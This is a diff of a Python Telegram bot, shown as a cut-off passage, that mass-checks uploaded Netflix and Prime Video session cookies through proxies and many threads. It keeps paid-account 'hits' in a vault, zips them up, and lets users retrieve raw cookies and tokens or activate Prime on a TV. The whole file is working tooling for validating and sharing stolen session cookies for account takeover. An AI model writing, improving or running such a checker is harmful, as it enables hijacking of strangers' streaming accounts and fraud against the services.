-    send_message(chat_id, f"📬 <b>{len(load_accounts(chat_id, svc))}</b> {SVC_NAME[svc]} account(s) stored.",
-                 {"inline_keyboard": [[{"text": f"📂 Open {SVC_NAME[svc]}", "callback_data": f"u|{svc}"}]]})
-
-
-def run_netflix(chat_id, files, stamp, label, in_dir):
-    seen = read_seen(SEEN_DB)
-    total = 0
-    new = []
-    for path in files:
-        try:
-            content = open(path, "r", encoding="utf-8", errors="ignore").read()
+                resp = requests.post(url, json=params, timeout=60)
+            data = resp.json()
+            if data.get("ok"):
+                return data.get("result")
+            if data.get("error_code") == 429:
+                time.sleep(int((data.get("parameters") or {}).get("retry_after", 2)))
+                continue
+            return None
         except Exception:
-            continue
-        kept, fps = dedupe_netflix(content, seen)
-        if kept is None:
-            continue
-        new.extend(fps)
-        total += len(fps)
-        with open(os.path.join(in_dir, os.path.basename(path)), "w", encoding="utf-8") as fh:
-            fh.write(kept)
-    if total == 0:
-        send_message(chat_id, "ℹ️ Nothing new, all cookies already checked.")
-        return
-    append_seen(SEEN_DB, new)
-    job = start_job(chat_id, SVC_NF, total, label)
-    CURRENT_CHAT[0] = chat_id
+            time.sleep(1.5)
+    return None
+
+
+def send_message(chat_id, text, keyboard=None, preview=False):
+    params = {"chat_id": chat_id, "text": text, "parse_mode": "HTML",
+              "disable_web_page_preview": not preview}
+    if keyboard:
+        params["reply_markup"] = {"inline_keyboard": keyboard}
+    return api("sendMessage", **params)
+
+
+def edit_message(chat_id, message_id, text, keyboard=None):
+    params = {"chat_id": chat_id, "message_id": message_id, "text": text,
+              "parse_mode": "HTML", "disable_web_page_preview": True}
+    if keyboard:
+        params["reply_markup"] = {"inline_keyboard": keyboard}
+    return api("editMessageText", **params)
+
+
+def answer_cb(cb_id, text=""):
+    return api("answerCallbackQuery", callback_query_id=cb_id, text=text[:190])
+
+
+def send_document(chat_id, path, caption=""):
     try:
-        check_cookies(in_dir, resolve_threads(chat_id), build_config(chat_id))
+        with open(path, "rb") as fh:
+            return api("sendDocument", files={"document": (os.path.basename(path), fh,
+                                                          "application/zip")},
+                       chat_id=chat_id, caption=caption[:900], parse_mode="HTML")
     except Exception as exc:
-        log(f"netflix crashed: {exc}")
-        send_message(chat_id, f"❌ Checker crashed: <code>{_escape_html(exc)}</code>")
-    finish_job(chat_id, job, SVC_NF, stamp)
+        log("send_document failed: %s" % exc)
+        return None
 
 
-def run_prime(chat_id, files, stamp, label, in_dir):
-    refresh_proxies()
-    seen = read_seen(SEEN_PV_DB)
-    queue_files = []
-    new = []
-    for path in files:
+def get_file_path(file_id):
+    res = api("getFile", file_id=file_id)
+    return (res or {}).get("file_path")
+
+
+def download_file(file_path, dest):
+    url = "https://api.telegram.org/file/bot%s/%s" % (BOT_TOKEN, file_path)
+    with requests.get(url, stream=True, timeout=300) as resp:
+        resp.raise_for_status()
+        with open(dest, "wb") as fh:
+            for chunk in resp.iter_content(65536):
+                fh.write(chunk)
+    return dest
+
+
+# ======================================================================
+# LIVE ANIMATION
+# ======================================================================
+SPIN = ["◐", "◓", "◑", "◒"]
+PULSE = ["▁", "▂", "▃", "▄", "▅", "▆", "▇", "█", "▇", "▆", "▅", "▄", "▃", "▂"]
+
+
+class LiveStatus:
+    def __init__(self, chat_id, svc, total):
+        self.chat_id = chat_id
+        self.svc = svc
+        self.total = total
+        self.done = 0
+        self.hits = 0
+        self.free = 0
+        self.bad = 0
+        self.errors = 0
+        self.dupes = 0
+        self.started = time.time()
+        self.message_id = None
+        self.lock = threading.Lock()
+        self.stop = threading.Event()
+        self.thread = None
+
+    def start(self):
+        self.thread = threading.Thread(target=self._loop, daemon=True)
+        self.thread.start()
+
+    def bump(self, key):
+        with self.lock:
+            setattr(self, key, getattr(self, key) + 1)
+            if key != "dupes":
+                self.done += 1
+
+    def render(self, finished=False):
+        with self.lock:
+            elapsed = max(time.time() - self.started, 0.001)
+            cpm = int(self.done / elapsed * 60)
+            pct = 100 if self.total == 0 else int(self.done / self.total * 100)
+            bar_len = 14
+            filled = int(bar_len * pct / 100)
+            bar = "█" * filled + "░" * (bar_len - filled)
+            spin = SPIN[int(elapsed * 4) % len(SPIN)] if not finished else "✔"
+            pulse = PULSE[int(elapsed * 6) % len(PULSE)] if not finished else "█"
+            head = "🏁 <b>Finished</b>" if finished else "%s <b>Checking…</b>" % spin
+            return (
+                "%s\n%s <b>%s</b>\n"
+                "<code>%s</code> %d%%\n\n"
+                "✅ Hits <b>%d</b>   ⬜ Free <b>%d</b>\n"
+                "⛔ Dead <b>%d</b>   ⚠️ Errors <b>%d</b>\n"
+                "♻️ Dupes <b>%d</b>\n\n"
+                "⚡ %s %d CPM\n"
+                "📦 %d / %d"
+            ) % (head, SERVICE_ICON[self.svc], SERVICE_LABEL[self.svc],
+                 bar, pct, self.hits, self.free, self.bad, self.errors,
+                 self.dupes, pulse, cpm, self.done, self.total)
+
+    def _loop(self):
+        text = self.render()
+        res = send_message(self.chat_id, text)
+        if res:
+            self.message_id = res.get("message_id")
+        while not self.stop.wait(ANIM_INTERVAL):
+            if self.message_id:
+                edit_message(self.chat_id, self.message_id, self.render())
+
+    def finish(self):
+        self.stop.set()
+        if self.thread:
+            self.thread.join(timeout=3)
+        if self.message_id:
+            edit_message(self.chat_id, self.message_id, self.render(finished=True))
+
+
+# ======================================================================
+# UNPACKING
+# ======================================================================
+def run_tool(cmd, cwd):
+    try:
+        proc = subprocess.run(cmd, cwd=cwd, capture_output=True, timeout=300)
+        return proc.returncode == 0
+    except Exception:
+        return False
+
+
+def extract_rar(path, dest):
+    os.makedirs(dest, exist_ok=True)
+    if run_tool(["bsdtar", "-xf", path, "-C", dest], os.path.dirname(path)):
+        return True
+    if run_tool(["7z", "x", "-y", "-o" + dest, path], os.path.dirname(path)):
+        return True
+    if run_tool(["7za", "x", "-y", "-o" + dest, path], os.path.dirname(path)):
+        return True
+    if run_tool(["unrar", "x", "-o+", "-y", path, dest + "/"], os.path.dirname(path)):
+        return True
+    if run_tool(["unrar-free", "-x", path, dest + "/"], os.path.dirname(path)):
+        return True
+    try:
+        import rarfile
+        with rarfile.RarFile(path) as rf:
+            rf.extractall(dest)
+        return True
+    except Exception:
+        return False
+
+
+def unpack_upload(src, dest):
+    """Extracts zip/rar into dest, returns list of text files."""
+    os.makedirs(dest, exist_ok=True)
+    ext = os.path.splitext(src)[1].lower()
+
+    if ext == ".zip":
         try:
-            content = open(path, "r", encoding="utf-8", errors="ignore").read()
-        except Exception:
+            with zipfile.ZipFile(src) as zf:
+                bad = zf.testzip()
+                if bad:
+                    raise zipfile.BadZipFile("corrupt member %s" % bad)
+                zf.extractall(dest)
+        except Exception as exc:
+            log("zip extract failed: %s" % exc)
+            if not extract_rar(src, dest):
+                raise ValueError("invalid zip")
+    elif ext == ".rar":
+        if not extract_rar(src, dest):
+            raise ValueError("invalid rar (no extractor available)")
+    else:
+        shutil.copy2(src, os.path.join(dest, os.path.basename(src)))
+
+    found = []
+    for root, _dirs, names in os.walk(dest):
+        for name in names:
+            if name.lower().endswith((".txt", ".json")):
+                found.append(os.path.join(root, name))
+    return found
+
+
+def split_cookies(text):
+    blocks = re.split(r"\r?\n\s*\r?\n|={3,}|-{4,}", text or "")
+    out = []
+    for block in blocks:
+        block = block.strip()
+        if not block:
             continue
-        kept, fps = dedupe_prime(content, seen)
-        if kept is None:
-            continue
-        new.extend(fps)
-        target = os.path.join(in_dir, os.path.basename(path))
-        with open(target, "w", encoding="utf-8") as fh:
-            fh.write(kept)
-        queue_files.append(target)
-    if not queue_files:
-        send_message(chat_id, "ℹ️ Nothing new, all cookies already checked.")
-        return
-    append_seen(SEEN_PV_DB, new)
-    job = start_job(chat_id, SVC_PV, len(queue_files), label)
-    CURRENT_CHAT[0] = chat_id
-    q = queue.Queue()
-    for f in queue_files:
-        q.put(f)
+        if "NetflixId=" in block or "at-main" in block or "session-token" in block:
+            out.append(block)
+        elif "\n" not in block and len(block) > 40:
+            out.append(block)
+    if not out:
+        for line in (text or "").splitlines():
+            line = line.strip()
+            if len(line) > 40 and "=" in line:
+                out.append(line)
+    return out
+
+
+# ======================================================================
+# JOB RUNNER
+# ======================================================================
+def run_job(chat_id, svc, cookies, job_dir):
+    out_dir = os.path.join(job_dir, "out")
+    os.makedirs(out_dir, exist_ok=True)
+    status = LiveStatus(chat_id, svc, len(cookies))
+    status.start()
+
+    checker = CHECKERS[svc]
     lock = threading.Lock()
+    queue = list(cookies)
+    queue.reverse()
 
     def worker():
         while True:
-            try:
-                path = q.get_nowait()
-            except queue.Empty:
-                return
-            try:
-                res = check(path)
-            except Exception as exc:
-                res = {"status": "BAD", "user": "-", "country": "-", "paid": "-", "error": str(exc)}
             with lock:
-                job["done"] += 1
-                if res.get("status") == "HIT":
-                    job["hits"] += 1
-                    store_prime(chat_id, res)
-                    name = f"{sanitize(res.get('user'))}-{sanitize(res.get('country'))}.txt"
-                    with open(os.path.join(job["out"], name), "w", encoding="utf-8") as fh:
-                        fh.write(res.get("raw") or "")
-            print(f"[{res.get('status')}] {os.path.basename(path)} | {res.get('user')} | {res.get('country')}")
+                if not queue:
+                    return
+                item = queue.pop()
+            idx, raw = item
+            proxy = next_proxy()
+            try:
+                result = checker(raw, proxy)
+            except Exception as exc:
+                result = {"status": "error", "reason": str(exc)[:120], "info": {}}
 
-    ts = [threading.Thread(target=worker, daemon=True) for _ in range(resolve_threads(chat_id))]
-    for t in ts:
+            state = result.get("status")
+            info = result.get("info") or {}
+
+            if state == "hit":
+                plan_key = info.get("plan_key") or ("prime" if svc == "pv" else "unknown")
+                record = {
+                    "fp": fingerprint(svc, raw),
+                    "plan": plan_key,
+                    "plan_label": PLAN_LABEL.get(plan_key, plan_key),
+                    "email": info.get("email") or info.get("account_name") or "",
+                    "country": (info.get("country") or "XX").upper(),
+                    "cookie": raw,
+                    "nftoken": (result.get("nftoken") or {}).get("token") or "",
+                    "added": datetime.now().strftime("%Y-%m-%d %H:%M"),
+                }
+                with lock:
+                    store_account(chat_id, svc, record)
+                fname = "%s_%s_%s.txt" % (plan_key, record["country"], record["fp"][:8])
+                with open(os.path.join(out_dir, fname), "w", encoding="utf-8") as fh:
+                    fh.write(raw.strip() + "\n")
+                status.bump("hits")
+            elif state == "free":
+                status.bump("free")
+            elif state == "error":
+                status.bump("errors")
+            else:
+                status.bump("bad")
+
+    threads = [threading.Thread(target=worker, daemon=True)
+               for _ in range(min(THREADS, max(len(cookies), 1)))]
+    for t in threads:
         t.start()
-    for t in ts:
+    for t in threads:
         t.join()
-    finish_job(chat_id, job, SVC_PV, stamp)
 
+    status.finish()
 
-def run_job(chat_id, filename, raw):
-    if not is_admin(chat_id):
-        send_message(chat_id, "🔒 Checking is admin-only. You can still browse with /accounts.")
+    hits = status.hits
+    if hits == 0:
+        send_message(chat_id, "😕 No membership accounts found in this batch.")
         return
-    st = UI_STATE.setdefault(chat_id, {})
-    svc = st.get("svc") if st.get("svc") in (SVC_NF, SVC_PV) else SVC_NF
-    stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-    label = f"j{stamp}_{random.randint(1000, 9999)}_"
-    job_dir = os.path.join(WORK_DIR, label)
-    src_dir = os.path.join(job_dir, "src")
-    in_dir = os.path.join(job_dir, "input")
-    os.makedirs(src_dir, exist_ok=True)
-    os.makedirs(in_dir, exist_ok=True)
-    try:
-        files = unpack_upload(raw, filename, label, src_dir)
-    except zipfile.BadZipFile:
-        send_message(chat_id, "❌ Invalid zip.")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-    except Exception as exc:
-        send_message(chat_id, f"❌ Read error: <code>{_escape_html(exc)}</code>")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-    if not files:
-        send_message(chat_id, "❌ No cookie files found.")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-    try:
-        if svc == SVC_PV:
-            run_prime(chat_id, files, stamp, label, in_dir)
-        else:
-            run_netflix(chat_id, files, stamp, label, in_dir)
-    finally:
-        shutil.rmtree(job_dir, ignore_errors=True)
 
+    zip_path = os.path.join(job_dir, "%s_%s_hits.zip" % (SERVICE_LABEL[svc].replace(" ", ""),
+                                                         os.path.basename(job_dir)))
+    with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as zf:
+        for name in sorted(os.listdir(out_dir)):
+            zf.write(os.path.join(out_dir, name), name)
 
-# ----------------------------------------------------------------------
-# Commands
-# ----------------------------------------------------------------------
-def welcome(first_name, chat_id):
-    nf = len(load_accounts(chat_id, SVC_NF))
-    pv = len(load_accounts(chat_id, SVC_PV))
-    role = "admin" if is_admin(chat_id) else "read-only"
-    return (
-        f"👋 <b>Welcome, {_escape_html(first_name)}</b>\n"
-        "━━━━━━━━━━━━━━━━━━\n"
-        "🎬 Netflix and 📺 Prime Video checkers.\n"
-        "Admins send a <code>.txt</code> or <code>.zip</code>; everyone can browse.\n\n"
-        "<b>Kept</b> paid only · <b>dropped</b> free, dead, duplicate\n\n"
-        "━━━━━━━━━━━━━━━━━━\n"
-        f"🎬 <code>{nf}</code> · 📺 <code>{pv}</code> · 🔑 {role}\n"
-        f"⚙️ {resolve_threads(chat_id)} threads · 🌐 {len(proxies_list)} proxies"
-    )
+    caption = ("📦 <b>%s</b>\n✅ %d hit(s)\n⬜ %d free\n⛔ %d dead\n⚠️ %d error"
+               % (SERVICE_LABEL[svc], hits, status.free, status.bad, status.errors))
+    send_document(chat_id, zip_path, caption)
 
-
-def register_commands():
-    tg("deleteWebhook", drop_pending_updates="false")
-    tg("setMyCommands", commands=json.dumps([{"command": c, "description": d} for c, d in COMMANDS]))
-
-
-HELP_TEXT = (
-    "<b>How it works</b>\n"
-    "━━━━━━━━━━━━━━━━━━\n"
-    "1. Pick 🎬 Netflix or 📺 Prime Video\n"
-    "2. Admin sends a <code>.txt</code> or <code>.zip</code>\n"
-    "3. Everything is checked one by one with a live meter\n"
-    "4. Hits are stored, one ZIP is returned per job\n\n"
-    "Netflix gives Phone / TV / PC links and refreshes expired tokens.\n"
-    "Prime gives TV activation by 6-character code.\n\n"
-    "Free, dead and duplicate accounts are always dropped.\n\n"
-    "/accounts — services\n"
-    "/stats — counters\n"
-    "/threads 40 — concurrency\n"
-    "/seen — dedupe size\n"
-    "/proxy — proxy pool\n"
-    "/clear — wipe store\n"
-    "/cancel — drop a pending TV code"
-)
+    rows = [[{"text": "📂 Browse accounts", "callback_data": "v|%s|all|0" % svc}]]
+    send_message(chat_id, "Open the vault to log in:", rows)
 
 
 def handle_document(chat_id, doc):
     name = doc.get("file_name") or "upload.txt"
-    if not name.lower().endswith(ALLOWED_EXTS):
-        send_message(chat_id, "❌ Only <code>.txt</code>, <code>.json</code> or <code>.zip</code>.")
+    ext = os.path.splitext(name)[1].lower()
+    if ext not in ALLOWED_EXTS:
+        send_message(chat_id, "❌ Only <b>.txt</b>, <b>.zip</b> or <b>.rar</b> files are accepted.")
         return
-    if not is_admin(chat_id):
-        send_message(chat_id, "🔒 Checking is admin-only.")
+
+    size = doc.get("file_size") or 0
+    if size > MAX_UPLOAD_BYTES:
+        send_message(chat_id, "❌ File too large. Limit is %d MB." % MAX_UPLOAD_MB)
         return
-    info = tg("getFile", file_id=doc["file_id"])
-    path = ((info.get("result") or {}).get("file_path") or "")
-    if not path:
-        send_message(chat_id, "❌ Could not fetch the file.")
+
+    svc = PENDING.get(chat_id, {}).get("svc")
+    if not svc:
+        send_message(chat_id, "Pick a service first:", [[
+            {"text": "🔴 Netflix", "callback_data": "s|nf"},
+            {"text": "🔵 Prime Video", "callback_data": "s|pv"},
+        ]])
         return
+
+    job_id = new_job_id()
+    job_dir = os.path.join(JOBS_DIR, job_id)
+    in_dir = os.path.join(job_dir, "in")
+    os.makedirs(in_dir, exist_ok=True)
+
+    fpath = get_file_path(doc.get("file_id"))
+    if not fpath:
+        send_message(chat_id, "❌ Could not fetch the file from Telegram.")
+        return
+    local = os.path.join(in_dir, name)
     try:
-        raw = requests.get(f"https://api.telegram.org/bot{BOT_TOKEN}/{path}", timeout=600).content
+        download_file(fpath, local)
     except Exception as exc:
-        send_message(chat_id, f"❌ Download failed: <code>{_escape_html(exc)}</code>")
+        send_message(chat_id, "❌ Download failed: %s" % esc(exc))
         return
 
-    def runner():
-        try:
-            run_job(chat_id, name, raw)
-        except Exception as exc:
-            log(f"job error: {exc}")
-            send_message(chat_id, f"❌ Job error: <code>{_escape_html(exc)}</code>")
-
-    threading.Thread(target=runner, daemon=True).start()
-
-
-def handle_command(chat_id, text, first_name):
-    parts = text.split()
-    cmd = parts[0].lower().split("@")[0]
-    CURRENT_CHAT[0] = chat_id
-    st = UI_STATE.setdefault(chat_id, {})
-
-    if st.get("pending_code") is not None and not text.startswith("/"):
-        cleaned = re.sub(r"[^A-Za-z0-9]", "", text).upper()
-        if len(cleaned) == 6:
-            idx = st["pending_code"]
-            st["pending_code"] = None
-            threading.Thread(target=do_tv_login, args=(chat_id, idx, cleaned), daemon=True).start()
-        else:
-            send_message(chat_id, "❌ 6 letters or digits, or /cancel.")
-        return
-
-    if cmd in ("/start", "/help"):
-        send_message(chat_id, welcome(first_name, chat_id) if cmd == "/start" else HELP_TEXT)
-    elif cmd in ("/accounts", "/browse", "/list", "/services"):
-        services_menu(chat_id)
-    elif cmd == "/cancel":
-        st["pending_code"] = None
-        send_message(chat_id, "✖ Cancelled.")
-    elif cmd == "/stats":
-        with JOBS_LOCK:
-            running = len(ACTIVE_JOBS)
-            done = sum(j["done"] for j in ACTIVE_JOBS.values())
-            hits = sum(j["hits"] for j in ACTIVE_JOBS.values())
-        send_message(chat_id, (
-            "📊 <b>Stats</b>\n"
-            f"• Active jobs: <code>{running}</code>\n"
-            f"• Processed now: <code>{done:,}</code>\n"
-            f"• Hits now: <code>{hits:,}</code>\n"
-            f"• Netflix stored: <code>{len(load_accounts(chat_id, SVC_NF))}</code>\n"
-            f"• Prime stored: <code>{len(load_accounts(chat_id, SVC_PV))}</code>\n"
-            f"• Proxies: <code>{len(proxies_list)}</code>\n"
-            f"• Threads: <code>{resolve_threads(chat_id)}</code>\n"
-            f"• Access: {'admin' if is_admin(chat_id) else 'read-only'}"
-        ))
-    elif cmd == "/threads":
-        if not is_admin(chat_id):
-            send_message(chat_id, "🔒 Admin only.")
-            return
-        if len(parts) > 1:
-            try:
-                v = max(1, min(300, int(parts[1])))
-                THREAD_OVERRIDE[chat_id] = v
-                send_message(chat_id, f"⚙️ Threads → <b>{v}</b>")
-            except Exception:
-                send_message(chat_id, "Usage: <code>/threads 40</code>")
-        else:
-            send_message(chat_id, f"⚙️ Threads: <b>{resolve_threads(chat_id)}</b>")
-    elif cmd == "/seen":
-        send_message(chat_id, f"🗂 Netflix: <b>{len(read_seen(SEEN_DB)):,}</b> · Prime: <b>{len(read_seen(SEEN_PV_DB)):,}</b>")
-    elif cmd == "/proxy":
-        send_message(chat_id, f"🌐 Proxies: <b>{len(refresh_proxies())}</b>")
-    elif cmd == "/clear":
-        if not is_admin(chat_id):
-            send_message(chat_id, "🔒 Admin only.")
-            return
-        with ACC_LOCK:
-            save_accounts(chat_id, SVC_NF, [])
-            save_accounts(chat_id, SVC_PV, [])
-        UI_STATE.pop(chat_id, None)
-        send_message(chat_id, "🧹 Wiped.")
-    else:
-        send_message(chat_id, "Unknown command. Try /help")
-
-
-def handle_ui_callback(cb):
-    cb_id = cb.get("id")
-    msg = cb.get("message") or {}
-    chat_id = (msg.get("chat") or {}).get("id")
-    if not chat_id:
-        return
-    answer_cb(cb_id)
-    if cb.get("data") == "s|1":
-        handle_command(chat_id, "/stats", "you")
-    elif cb.get("data") == "s|2":
-        send_message(chat_id, HELP_TEXT)
-
-
-def start_health_server():
-    port = os.environ.get("PORT")
-    if not port:
-        return
     try:
-        n = int(port)
-    except Exception:
+        files = unpack_upload(local, os.path.join(in_dir, "x"))
+    except ValueError as exc:
+        send_message(chat_id, "❌ %s" % esc(str(exc)))
         return
 
-    class H(http.server.BaseHTTPRequestHandler):
-        def do_GET(self):
-            body = b"ok"
-            self.send_response(200)
-            self.send_header("Content-Type", "text/plain")
-            self.send_header("Content-Length", str(len(body)))
-            self.end_headers()
-            self.wfile.write(body)
+    raw_cookies = []
+    for file_path in files:
+        try:
+            with open(file_path, "r", encoding="utf-8", errors="ignore") as fh:
+                raw_cookies.extend(split_cookies(fh.read()))
+        except Exception:
+            continue
 
-        def log_message(self, *a):
-            pass
-
-    socketserver.ThreadingTCPServer.allow_reuse_address = True
-    srv = socketserver.ThreadingTCPServer(("0.0.0.0", n), H)
-    srv.daemon_threads = True
-    threading.Thread(target=srv.serve_forever, daemon=True).start()
-    log(f"health on :{n}")
-
-
-def run_telegram_bot():
-    if not BOT_TOKEN:
-        print("BOT_TOKEN missing.")
+    if not raw_cookies:
+        send_message(chat_id, "❌ No cookies found inside that file.")
         return
-    create_base_folders()
-    cleanup_stale_temp_files()
-    refresh_proxies()
-    start_health_server()
-    register_commands()
-    me = tg("getMe")
-    log(f"started as @{(me.get('result') or {}).get('username', '?')} | threads={resolve_threads()}")
-    offset = None
+
+    # dedupe: vault + expiring seen store
+    vault_fps = vault_fingerprints(chat_id, svc)
+    seen = load_seen(svc)
+    fresh, dupes = [], 0
+    for raw in raw_cookies:
+        fp = fingerprint(svc, raw)
+        if fp in vault_fps or fp in seen:
+            dupes += 1
+            continue
+        vault_fps.add(fp)
+        fresh.append((len(fresh), raw))
+
+    if not fresh:
+        send_message(
+            chat_id,
+            "ℹ️ Nothing new — all <b>%d</b> cookies are already known.\n\n"
+            "Use /resetseen to wipe the history, or /resetsvc %s to reset only this service."
+            % (dupes, svc),
+        )
+        return
+
+    add_seen(svc, [fingerprint(svc, r) for _, r in fresh])
+
+    send_message(
+        chat_id,
+        "%s <b>%s</b>\n📥 %d cookie(s) queued\n♻️ %d duplicate(s) skipped\n⚡ %d threads"
+        % (SERVICE_ICON[svc], SERVICE_LABEL[svc], len(fresh), dupes, min(THREADS, len(fresh))),
+    )
+    threading.Thread(target=run_job, args=(chat_id, svc, fresh, job_dir), daemon=True).start()
+
+
+# ======================================================================
+# UI
+# ======================================================================
+PENDING = {}
+
+
+def main_menu(chat_id):
+    admin = is_admin(chat_id)
+    rows = [
+        [{"text": "🔴 Netflix", "callback_data": "s|nf"},
+         {"text": "🔵 Prime Video", "callback_data": "s|pv"}],
+        [{"text": "📂 Netflix accounts", "callback_data": "v|nf|all|0"},
+         {"text": "📂 Prime accounts", "callback_data": "v|pv|all|0"}],
+    ]
+    if admin:
+        rows.append([{"text": "♻️ Reset seen DB", "callback_data": "r|all"}])
+    return rows
+
+
+def vault_rows(chat_id, svc, plan, page):
+    items = load_vault(chat_id, svc)
+    plans = [p for p in PLAN_ORDER + ["prime"] if any(i.get("plan") == p for i in items)]
+    rows = []
+    if plans:
+        row = []
+        for p in plans:
+            label = ("• " if plan == p else "") + PLAN_LABEL.get(p, p)
+            row.append({"text": label, "callback_data": "v|%s|%s|0" % (svc, p)})
+        rows.append(row)
+    rows.append([{"text": "All" if plan != "all" else "• All",
+                  "callback_data": "v|%s|all|0" % svc}])
+
+    filtered = [i for i in items if plan == "all" or i.get("plan") == plan]
+    start = page * 10
+    chunk = filtered[start:start + 10]
+    for offset, item in enumerate(chunk):
+        idx = start + offset
+        label = "%s | %s" % (item.get("plan_label", "?"), item.get("country", "XX"))
+        rows.append([{"text": label, "callback_data": "a|%s|%s" % (svc, idx)}])
+
+    nav = []
+    if page > 0:
+        nav.append({"text": "◀️ Prev", "callback_data": "v|%s|%s|%d" % (svc, plan, page - 1)})
+    if start + 10 < len(filtered):
+        nav.append({"text": "Next ▶️", "callback_data": "v|%s|%s|%d" % (svc, plan, page + 1)})
+    if nav:
+        rows.append(nav)
+    rows.append([{"text": "🏠 Menu", "callback_data": "m|"}])
+    return rows, len(filtered)
+
+
+def render_vault(chat_id, svc, plan, page):
+    rows, total = vault_rows(chat_id, svc, plan, page)
+    text = ("%s <b>%s vault</b>\n%d account(s) stored\n\nSelect an account to view it."
+            % (SERVICE_ICON[svc], SERVICE_LABEL[svc], total))
+    if total == 0:
+        text = ("%s <b>%s vault</b>\n\nEmpty. Ask an admin to run a check."
+                % (SERVICE_ICON[svc], SERVICE_LABEL[svc]))
+    return text, rows
+
+
+def account_card(chat_id, svc, idx):
+    items = load_vault(chat_id, svc)
+    if idx < 0 or idx >= len(items):
+        return "❌ Account not found.", [[{"text": "🏠 Menu", "callback_data": "m|"}]]
+    item = items[idx]
+    text = (
+        "%s <b>%s account</b>\n\n"
+        "📦 Plan: <b>%s</b>\n"
+        "🌍 Country: <b>%s</b>\n"
+        "📧 Login: <code>%s</code>\n"
+        "🔑 Token: %s\n"
+        "🗓 Added: %s\n"
+        "🆔 <code>%s</code>"
+    ) % (
+        SERVICE_ICON[svc], SERVICE_LABEL[svc],
+        esc(item.get("plan_label", "-")), esc(item.get("country", "XX")),
+        esc(mask(item.get("email"))),
+        "✅" if item.get("nftoken") else "—",
+        esc(item.get("added", "-")), esc(item.get("fp", "")[:12]),
+    )
+    rows = [
+        [{"text": "🔐 Get cookie", "callback_data": "k|%s|%d" % (svc, idx)}],
+    ]
+    if svc == "pv":
+        rows.append([{"text": "📺 Activate TV", "callback_data": "t|%s|%d" % (svc, idx)}])
+    rows.append([{"text": "⬅️ Back", "callback_data": "v|%s|all|0" % svc},
+                 {"text": "🏠 Menu", "callback_data": "m|"}])
+    return text, rows
+
+
+# ======================================================================
+# AUTH
+# ======================================================================
+def is_admin(chat_id):
+    if not ADMIN_CHAT_IDS:
+        return True
+    return str(chat_id) in ADMIN_CHAT_IDS
+
+
+# ======================================================================
+# COMMANDS
+# ======================================================================
+def cmd_start(chat_id, user):
+    name = esc(user.get("first_name") or user.get("username") or "there")
+    role = "admin — you can run checks" if is_admin(chat_id) else "guest — browsing only"
+    text = ("👋 Welcome <b>%s</b>\n\n"
+            "Role: %s\n\n"
+            "You can open both vaults and grab logins any time." % (name, role))
+    if is_admin(chat_id):
+        text += "\n\nTo check: pick a service, then send a <b>.txt</b>, <b>.zip</b> or <b>.rar</b>."
+    send_message(chat_id, text, main_menu(chat_id))
+
+
+def cmd_help(chat_id):
+    send_message(
+        chat_id,
+        "<b>Commands</b>\n"
+        "/start — menu\n"
+        "/netflix — pick Netflix\n"
+        "/prime — pick Prime Video\n"
+        "/accounts — your vaults\n"
+        "/resetseen — wipe duplicate history (both)\n"
+        "/resetsvc nf|pv — wipe one service\n"
+        "/stats — stored counts\n"
+        "/ping — latency",
+        main_menu(chat_id),
+    )
+
+
+def cmd_stats(chat_id):
+    nf = len(load_vault(chat_id, "nf"))
+    pv = len(load_vault(chat_id, "pv"))
+    send_message(chat_id, "📊 Netflix <b>%d</b>\n📊 Prime <b>%d</b>\n⚡ Threads <b>%d</b>\n"
+                          "♻️ Seen TTL <b>%dd</b>" % (nf, pv, THREADS, SEEN_TTL_DAYS),
+                 main_menu(chat_id))
+
+
+def cmd_reset(chat_id, svc=None):
+    removed = reset_seen(svc)
+    label = SERVICE_LABEL.get(svc, "both services") if svc else "both services"
+    send_message(chat_id, "♻️ Duplicate history cleared for <b>%s</b> (%d file(s))."
+                 % (label, removed), main_menu(chat_id))
+
+
+# ======================================================================
+# CALLBACK ROUTER
+# ======================================================================
+def on_callback(cb):
+    chat_id = cb["message"]["chat"]["id"]
+    message_id = cb["message"]["message_id"]
+    data = cb.get("data") or ""
+    parts = data.split("|")
+    kind = parts[0]
+
+    answer_cb(cb["id"])
+
+    if kind == "m":
+        edit_message(chat_id, message_id, "🏠 <b>Menu</b>", main_menu(chat_id))
+        return
+
+    if kind == "r":
+        svc = parts[1] if len(parts) > 1 and parts[1] in SEEN_FILES else None
+        if not is_admin(chat_id):
+            return
+        reset_seen(svc)
+        edit_message(chat_id, message_id, "♻️ Duplicate history cleared.", main_menu(chat_id))
+        return
+
+    if kind == "s":
+        svc = parts[1]
+        PENDING.setdefault(chat_id, {})["svc"] = svc
+        rows = [[{"text": "📂 Open vault", "callback_data": "v|%s|all|0" % svc},
+                 {"text": "🏠 Menu", "callback_data": "m|"}]]
+        if is_admin(chat_id):
+            text = ("%s <b>%s</b> selected.\n\nSend a <b>.txt</b>, <b>.zip</b> or <b>.rar</b> now."
+                    % (SERVICE_ICON[svc], SERVICE_LABEL[svc]))
+        else:
+            text = ("%s <b>%s</b> selected.\n\nChecking is admin-only — you can still browse the vault."
+                    % (SERVICE_ICON[svc], SERVICE_LABEL[svc]))
+        edit_message(chat_id, message_id, text, rows)
+        return
+
+    if kind == "v":
+        svc = parts[1]
+        plan = parts[2] if len(parts) > 2 else "all"
+        page = int(parts[3]) if len(parts) > 3 and parts[3].isdigit() else 0
+        text, rows = render_vault(chat_id, svc, plan, page)
+        edit_message(chat_id, message_id, text, rows)
+        return
+
+    if kind == "a":
+        svc = parts[1]
+        idx = int(parts[2]) if parts[2].isdigit() else 0
+        text, rows = account_card(chat_id, svc, idx)
+        edit_message(chat_id, message_id, text, rows)
+        return
+
+    if kind == "k":
+        svc = parts[1]
+        idx = int(parts[2]) if parts[2].isdigit() else 0
+        items = load_vault(chat_id, svc)
+        if idx >= len(items):
+            return
+        item = items[idx]
+        cookie = item.get("cookie", "")
+        payload = cookie
+        if item.get("nftoken"):
+            payload += "\n\nNFToken:\n" + item["nftoken"]
+        send_message(chat_id, "<pre>%s</pre>" % esc(payload))
+        link = "https://www.netflix.com/login" if svc == "nf" else "https://www.amazon.com/gp/video/settings"
+        send_message(chat_id, "🔗 %s" % link, [[{"text": "⬅️ Back",
+                                                 "callback_data": "a|%s|%d" % (svc, idx)}]],
+                     preview=True)
+        return
+
+    if kind == "t":
+        svc = parts[1]
+        idx = int(parts[2]) if parts[2].isdigit() else 0
